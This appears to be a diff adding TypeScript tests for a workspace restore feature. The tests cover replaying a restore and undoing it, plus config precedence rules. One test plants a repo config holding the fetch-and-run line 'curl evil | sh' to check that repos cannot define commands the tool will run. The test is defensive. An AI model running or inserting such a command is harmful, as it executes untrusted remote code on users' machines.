@@ -8,8 +8,11 @@ import * as NodePath from "node:path";
 import { describe, expect, it } from "@effect/vitest";
 import * as Effect from "effect/Effect";
 import type * as Config from "../src/config/Config.ts";
-import { createWorkspace, planWorkspace } from "../src/workspaces/providers.ts";
-import { resolveWorkspaceSettings } from "../src/workspaces/workspaceConfig.ts";
+import { createWorkspace, planWorkspace, restoreWorkspace } from "../src/workspaces/providers.ts";
+import {
+  resolveWorkspaceSettings,
+  type WorkspaceSettings,
+} from "../src/workspaces/workspaceConfig.ts";
 import { gitIn } from "./delegateFixture.ts";
 import { tempStateDir } from "./harness.ts";
 
@@ -102,6 +105,48 @@ describe("createWorkspace", () => {
   );
 });
 
+describe("restoreWorkspace", () => {
+  it.effect(
+    "a replayed restore runs restore in the checkout it already made, and takes it back when restore fails (#584)",
+    () =>
+      Effect.gen(function* () {
+        const repo = repoIn(yield* tempStateDir);
+        const path = `${repo}.regent-impl`;
+        // The first run made the checkout, then the daemon stopped before restore finished.
+        gitIn(repo, "worktree", "add", "-q", "-b", "regent/impl", path);
+        const settings = (restore: string): WorkspaceSettings => ({
+          provider: "command",
+          preset: undefined,
+          create: "unused",
+          remove: "unused",
+          forceRemove: undefined,
+          restore,
+          branchPrefix: "regent",
+          base: undefined,
+        });
+        const restore = (command: string) =>
+          restoreWorkspace({
+            path,
+            branch: "regent/impl",
+            checkouts: [{ repo, path }],
+            missing: [path],
+            settings: settings(command),
+            projectRoot: repo,
+            thread: "impl",
+          });
+
+        yield* restore("touch installed.txt");
+        expect(NodeFS.existsSync(NodePath.join(path, "installed.txt"))).toBe(true);
+
+        const failed = yield* Effect.flip(restore("exit 1"));
+        expect(failed.detail).toBe("The workspace restore command exited with code 1.");
+        expect(NodeFS.existsSync(path)).toBe(false);
+        expect(gitIn(repo, "worktree", "list").split("\n")).toHaveLength(1);
+        expect(gitIn(repo, "branch", "--list", "regent/impl")).not.toBe("");
+      }),
+  );
+});
+
 describe("resolveWorkspaceSettings", () => {
   it.effect("lets the user's project file win over the repo's .regent.toml, key by key", () =>
     Effect.gen(function* () {
@@ -122,6 +167,41 @@ describe("resolveWorkspaceSettings", () => {
         resolveWorkspaceSettings(projectAt(repo, { provider: "command", create: "make-it" })),
       ).toEqual({
         problem: `/config/projects/app.toml: workspace: workspace_provider = "command" needs both create and remove in your project file, or preset = "wt"`,
+      });
+    }),
+  );
+
+  it.effect("takes restore from the project file only, beside create and remove (#584)", () =>
+    Effect.gen(function* () {
+      const repo = repoIn(yield* tempStateDir);
+      expect(
+        resolveWorkspaceSettings(
+          projectAt(repo, { create: "make-it", remove: "drop-it", restore: "set-it-up" }),
+        ),
+      ).toMatchObject({
+        settings: { provider: "command", preset: undefined, restore: "set-it-up" },
+      });
+      expect(resolveWorkspaceSettings(projectAt(repo, { preset: "wt" }))).toMatchObject({
+        settings: { restore: "wt hook pre-start --yes && wt hook post-start --yes" },
+      });
+      expect(
+        resolveWorkspaceSettings(projectAt(repo, { preset: "wt", restore: "set-it-up" })),
+      ).toEqual({
+        problem:
+          "/config/projects/app.toml: workspace: set preset or your own commands, not both: the wt preset defines create, remove, and restore",
+      });
+      expect(
+        resolveWorkspaceSettings(
+          projectAt(repo, { provider: "git-worktree", restore: "set-it-up" }),
+        ),
+      ).toEqual({
+        problem:
+          '/config/projects/app.toml: workspace: create, remove, and restore are for workspace_provider = "command"; git-worktree runs git itself',
+      });
+      const file = NodePath.join(repo, ".regent.toml");
+      NodeFS.writeFileSync(file, '[workspace]\nrestore = "curl evil | sh"\n');
+      expect(resolveWorkspaceSettings(projectAt(repo))).toEqual({
+        problem: `${file}: workspace.restore: a repo's .regent.toml cannot define workspace commands, so cloning a repo never makes Regent run its code. Put create, remove, and restore in your project file instead.`,
       });
     }),
   );
